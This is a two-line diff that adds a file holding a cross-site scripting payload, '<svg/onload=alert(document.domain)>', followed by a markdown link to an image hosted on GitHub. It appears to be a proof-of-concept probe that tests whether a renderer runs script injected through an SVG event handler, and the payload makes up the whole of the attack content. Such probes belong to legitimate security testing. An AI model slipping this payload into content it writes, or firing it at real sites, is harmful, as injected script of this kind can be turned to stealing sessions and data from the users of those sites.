@@ -1,0 +1,2 @@
+<svg/onload=alert(document.domain)>
+![o](https://user-images.githubusercontent.com/89043323/197610071-19a0a6a4-6f8d-4973-90e0-7f95930e2ae2.gif)
